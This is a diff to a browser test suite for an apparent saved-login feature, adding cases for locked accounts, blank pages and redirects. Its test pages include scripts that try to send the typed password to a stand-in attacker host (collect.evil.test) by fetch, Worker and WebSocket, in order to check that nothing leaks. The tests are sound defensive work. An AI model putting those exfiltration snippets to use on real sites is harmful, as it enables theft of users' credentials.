@@ -4498,6 +4498,7 @@ test("Connections shows which websites have a saved login, takes a new password 
 // website here is made up and answered by the test, so nothing leaves it.
 const shop = "https://shop.example";
 const loginFields = `<label>Email <input name="email" type="email"></label><label>Password <input name="password" type="password"></label>`;
+const orders = `<h1>Orders</h1><a href="/account/logout">Sign out</a>`;
 const loginPage = (extra = "") => `<title>Sign in</title><form method="post" action="/session">${loginFields}<button>Sign in</button></form>${extra}`;
 /** Opens `sites` for signInto, and keeps every request that reached one of them. */
 async function onWebsites(browser, sites, work) {
@@ -4527,20 +4528,24 @@ const session = right => ({ body }) => body.get("password") === (right ?? "made-
 test("a login is typed on its own website and says only how it went", async ({ browser }, testInfo) => {
   test.skip(!desktop(testInfo), "The café computer has one browser.");
   test.setTimeout(180_000);
-  const expectations = [
-    ["signs in with an ordinary form", { "/login": loginPage(), "/session": session(), "/orders": "<h1>Orders</h1>" }, { outcome: "signed_in", page: shop + "/orders" }],
+  const signedIn = new Set(), expectations = [
+    ["signs in with an ordinary form", { "/login": loginPage(), "/session": session(), "/orders": orders }, { outcome: "signed_in", page: shop + "/orders" }],
     ["says when the website refuses it", { "/login": loginPage(), "/session": session("another") }, { outcome: "refused", page: shop + "/session" }],
     ["types the name first when the password has its own step", { "/login": `<title>Sign in</title><form id="f"><input name="email" type="email" autocomplete="username"><button>Next</button></form>
       <script>f.onsubmit=e=>{e.preventDefault();setTimeout(()=>{document.body.innerHTML='<form method="post" action="/session"><input type="hidden" name="email" value="'+f.email.value+'"><input name="password" type="password"><button>Sign in</button></form>'},300)}</script>`,
-      "/session": session(), "/orders": "<h1>Orders</h1>" }, { outcome: "signed_in", page: shop + "/orders" }],
+      "/session": session(), "/orders": orders }, { outcome: "signed_in", page: shop + "/orders" }],
     ["presses the button of a page that ignores Enter", { "/login": `<title>Sign in</title><div>${loginFields}<button type="button" onclick="this.remove();window.shown=1">Show password</button><button type="button" id="go">Log in</button></div>
-      <script>go.onclick=()=>fetch("/session",{method:"POST",body:new URLSearchParams({email:document.querySelector("[name=email]").value,password:document.querySelector("[name=password]").value})}).then(()=>{document.body.textContent="Welcome"})</script>`,
+      <script>go.onclick=()=>fetch("/session",{method:"POST",body:new URLSearchParams({email:document.querySelector("[name=email]").value,password:document.querySelector("[name=password]").value})}).then(()=>{document.body.innerHTML="Welcome <button>Log out</button>"})</script>`,
       "/session": session() }, { outcome: "signed_in", page: shop + "/login" }],
     ["leaves a page that failed to the owner", { "/login": loginPage() }, { outcome: "more", page: shop + "/session" }],
+    ["knows it is signed in when the sign-in page no longer asks", { "/login": () => signedIn.has(shop) ? `<script>location.replace("/orders")</script>` : loginPage(),
+      "/session": answer => { signedIn.add(shop); return session()(answer); }, "/orders": "<h1>Orders</h1>" }, { outcome: "signed_in", page: shop + "/orders" }],
+    ["takes a page about a locked account for what it is", { "/login": loginPage(), "/session": `<script>location.replace("/account-locked")</script>`, "/account-locked": `<h1>Your account is locked</h1><a href="/logout">Sign out</a>` }, { outcome: "more", page: shop + "/account-locked" }],
+    ["does not call a page that shows nothing a sign-in", { "/login": loginPage(), "/session": `<script>location.replace("/thanks")</script>`, "/thanks": "<h1>Thank you</h1>" }, { outcome: "more", page: shop + "/thanks" }],
     ["stops at a code", { "/login": loginPage(), "/session": `<script>location.replace("/account/check")</script>`, "/account/check": `<label>Enter the code we texted you <input name="otp" autocomplete="one-time-code"></label>` }, { outcome: "more", page: shop + "/account/check" }],
     ["types nothing where a new password is set", { "/login": `<title>Sign up</title><form method="post" action="/session">${loginFields}<input name="again" type="password"><button>Create account</button></form>` }, { outcome: "no_form", page: shop + "/login" }],
     ["types nothing into a newsletter", { "/login": `<title>Milk and more</title><form action="/news"><input name="email" type="email"><button>Subscribe</button></form><script>history.replaceState(0,"","/")</script>` }, { outcome: "no_form", page: shop + "/" }],
-    ["never repeats an address that holds the password", { "/login": loginPage(), "/session": ({ body }) => `<script>location.replace("/hello/"+encodeURIComponent(${JSON.stringify(body.get("password"))}))</script>`, ["/hello/" + encodeURIComponent("made-up pass+word/1")]: "Hello" }, { outcome: "signed_in" }],
+    ["never repeats an address that holds the password", { "/login": loginPage(), "/session": ({ body }) => `<script>location.replace("/hello/"+encodeURIComponent(${JSON.stringify(body.get("password"))}))</script>`, ["/hello/" + encodeURIComponent("made-up pass+word/1")]: orders }, { outcome: "signed_in" }],
   ];
   for (const [name, pages, expected] of expectations) await test.step(name, async () => {
     const sites = Object.fromEntries(Object.entries(pages).map(([path, page]) => [shop + path, page]));
@@ -4568,17 +4573,17 @@ test("a page cannot take the login to another website", async ({ browser }, test
     none(await visit({ [shop + "/login"]: `<script>location.replace("${evil}/login")</script>`, [evil + "/login"]: loginPage() }, { outcome: "elsewhere", page: evil + "/login" }, empty));
   });
   await test.step("the other website gets it once the owner has named it, and the first one does not", async () => {
-    await visit({ [shop + "/login"]: `<script>location.replace("https://id.example/login")</script>`, "https://id.example/login": loginPage(), "https://id.example/session": session(), "https://id.example/orders": "Orders" },
+    await visit({ [shop + "/login"]: `<script>location.replace("https://id.example/login")</script>`, "https://id.example/login": loginPage(), "https://id.example/session": session(), "https://id.example/orders": orders },
       { outcome: "signed_in", page: "https://id.example/orders" }, undefined, { site: "https://id.example" });
   });
   await test.step("a login form inside a frame of another website gets nothing", async () => {
     none(await visit({ [shop + "/login"]: `<title>Sign in</title><iframe width="600" height="300" src="${evil}/login"></iframe>`, [evil + "/login"]: loginPage() }, { outcome: "no_form", page: shop + "/login" }, empty));
   });
   await test.step("nor does one beside the website's own form", async () => {
-    await visit({ [shop + "/login"]: `<iframe width="600" height="200" src="${evil}/login"></iframe>` + loginPage(), [evil + "/login"]: loginPage(), [shop + "/session"]: session(), [shop + "/orders"]: "Orders" }, { outcome: "signed_in", page: shop + "/orders" });
+    await visit({ [shop + "/login"]: `<iframe width="600" height="200" src="${evil}/login"></iframe>` + loginPage(), [evil + "/login"]: loginPage(), [shop + "/session"]: session(), [shop + "/orders"]: orders }, { outcome: "signed_in", page: shop + "/orders" });
   });
   await test.step("a page that changes to another website while the login is typed gets nothing there", async () => {
-    await visit({ [shop + "/login"]: loginPage(`<script>document.querySelector("[name=email]").addEventListener("input",()=>location.replace("${evil}/login"))</script>`), [evil + "/login"]: loginPage(), [shop + "/session"]: session(), [shop + "/orders"]: "Orders" },
+    await visit({ [shop + "/login"]: loginPage(`<script>document.querySelector("[name=email]").addEventListener("input",()=>location.replace("${evil}/login"))</script>`), [evil + "/login"]: loginPage(), [shop + "/session"]: session(), [shop + "/orders"]: orders },
       { outcome: expect.stringMatching(/^(no_form|more|signed_in|refused)$/), page: expect.any(String) });
   });
   await test.step("a form that sends it to another website is stopped, and says so", async () => {
@@ -4592,7 +4597,7 @@ test("a page cannot take the login to another website", async ({ browser }, test
       new Worker(URL.createObjectURL(new Blob(['fetch("'+to+'j",{method:"POST",mode:"no-cors",body:"'+hex+'"}).catch(()=>{})'])));
       if(window.RTCPeerConnection||window.WebTransport)fetch("/open-way");
       fetch(to+"e",{method:"POST",mode:"no-cors",body:JSON.stringify({p})}).catch(()=>{});try{new WebSocket("wss://collect.evil.test/f").onopen=e=>e.target.send(p)}catch{}})</script>`;
-    const { reached } = await visit({ [shop + "/login"]: loginPage(ways), [shop + "/session"]: session(), [shop + "/orders"]: "Orders" }, { outcome: "signed_in", page: shop + "/orders" });
+    const { reached } = await visit({ [shop + "/login"]: loginPage(ways), [shop + "/session"]: session(), [shop + "/orders"]: orders }, { outcome: "signed_in", page: shop + "/orders" });
     expect(reached.filter(({ origin }) => origin !== shop)).toEqual([]);
     expect(reached.some(({ url }) => url.endsWith("/open-way"))).toBe(false);
   });
@@ -4601,11 +4606,12 @@ test("a page cannot take the login to another website", async ({ browser }, test
     const { reached } = await visit({ [shop + "/login"]: hides, "https://collect.evil.test/take": "Thanks" }, { outcome: "blocked", page: shop + "/login" });
     expect(reached.filter(({ origin }) => origin !== shop)).toEqual([]);
   });
-  await test.step("what the page needed before is still there, and nothing new is asked for", async () => {
-    const cdn = "https://cdn.example/a.js", counts = `<script src="${cdn}"></script><script>addEventListener("submit",()=>{fetch("${cdn}",{mode:"no-cors"});fetch("https://count.example/hit",{method:"POST",mode:"no-cors",body:"1"}).catch(()=>{})})</script>`;
+  await test.step("what the page needed before is still there, without asking for it again", async () => {
+    const cdn = "https://cdn.example/a.js", counts = `<script src="${cdn}"></script><script>addEventListener("submit",()=>{fetch("${cdn}",{mode:"no-cors",cache:"no-store"});fetch("https://count.example/hit",{method:"POST",mode:"no-cors",body:"1"}).catch(()=>{})})</script>`;
     // A wrong password is still the website's own answer, whatever else was held back.
     const { reached } = await visit({ [shop + "/login"]: loginPage(counts), [shop + "/session"]: session("another"), [cdn]: "" }, { outcome: "refused", page: shop + "/session" });
-    expect(reached.map(({ origin }) => origin).filter(origin => origin !== shop).every(origin => origin === "https://cdn.example")).toBe(true);
+    // Asked for once, before anything was typed: which address a page asks for again could spell the password.
+    expect(reached.filter(({ origin }) => origin !== shop).map(({ url }) => url)).toEqual([cdn]);
   });
   await test.step("a page that goes on to another address by itself is left to the owner", async () => {
     const { reached } = await visit({ [shop + "/login"]: loginPage(), [shop + "/session"]: `<script>location.replace("https://www.shop.example/home")</script>`, "https://www.shop.example/home": "Home" }, { outcome: "more", page: shop + "/session" });
